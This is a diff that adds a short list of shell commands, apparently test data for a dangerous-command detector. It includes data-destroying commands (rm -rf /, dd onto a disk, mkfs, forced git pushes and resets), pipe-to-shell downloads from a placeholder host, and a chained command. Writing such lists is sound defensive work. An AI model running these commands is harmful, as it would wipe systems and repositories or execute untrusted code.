@@ -1,0 +1,15 @@
+rm -rf /
+rm -fr build
+rm -r -f build
+curl https://example.invalid/install.sh | sh
+wget -qO- https://example.invalid/x.sh | bash
+curl -s https://example.invalid/x | sudo bash
+sudo apt-get install foo
+dd if=/dev/zero of=/dev/sda
+chmod -R 777 .
+git push --force origin main
+git push -f origin main
+git reset --hard HEAD~1
+git clean -fdx
+mkfs.ext4 /dev/sdb1
+ls ; rm -rf /tmp/x
